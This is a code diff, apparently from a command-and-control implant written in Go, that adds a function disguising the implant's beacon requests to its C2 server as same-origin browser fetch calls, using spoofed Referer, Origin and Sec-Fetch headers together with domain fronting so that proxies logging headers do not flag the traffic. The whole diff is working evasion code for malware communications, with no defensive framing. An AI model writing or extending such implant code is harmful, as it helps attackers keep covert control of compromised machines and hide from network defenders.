@@ -23,6 +23,47 @@ import (
 // the implant into an unbounded buffer.
 const maxBeaconResponseBytes = protocol.MaxBeaconFrameSize
 
+// applyBrowserFetchCamouflage gives the beacon request the metadata a
+// same-origin fetch() from the site itself carries: a Referer page, an Origin
+// on writes, and the Sec-Fetch triple. Without them the request advertises
+// "custom client" to any proxy that logs headers, no matter how good the UA
+// is. Profile-supplied headers are applied afterwards, so an explicit
+// Referer/Origin/Sec-Fetch still wins.
+func applyBrowserFetchCamouflage(req *http.Request, domainFront string) {
+	if req == nil || req.URL == nil {
+		return
+	}
+	scheme := req.URL.Scheme
+	if scheme == "" {
+		scheme = "http"
+	}
+	host := req.URL.Host
+	if domainFront != "" {
+		host = domainFront
+	}
+	if host == "" {
+		return
+	}
+	origin := scheme + "://" + host
+	if req.Header.Get("Referer") == "" {
+		req.Header.Set("Referer", origin+"/")
+	}
+	// Browsers attach Origin to state-changing requests (POST/PUT/PATCH),
+	// not to plain GET/HEAD fetches.
+	if req.Method != http.MethodGet && req.Method != http.MethodHead && req.Header.Get("Origin") == "" {
+		req.Header.Set("Origin", origin)
+	}
+	if req.Header.Get("Sec-Fetch-Site") == "" {
+		req.Header.Set("Sec-Fetch-Site", "same-origin")
+	}
+	if req.Header.Get("Sec-Fetch-Mode") == "" {
+		req.Header.Set("Sec-Fetch-Mode", "cors")
+	}
+	if req.Header.Get("Sec-Fetch-Dest") == "" {
+		req.Header.Set("Sec-Fetch-Dest", "empty")
+	}
+}
+
 func writeBeaconFrame(w io.Writer, body []byte) error {
 	return protocol.WriteFrame(w, body, maxBeaconResponseBytes)
 }
@@ -249,6 +290,7 @@ func sendToC2(idx int, body []byte) []byte {
 	req.Header.Set("Accept-Language", "en-US,en;q=0.9")
 	req.Header.Set("Accept-Encoding", "gzip, deflate, br")
 	req.Header.Set("Connection", "keep-alive")
+	applyBrowserFetchCamouflage(req, DomainFront)
 	if activeHeaders := getActiveHeaders(); len(activeHeaders) > 0 {
 		for _, k := range sortedHeaderKeys(activeHeaders) {
 			req.Header.Set(k, activeHeaders[k])
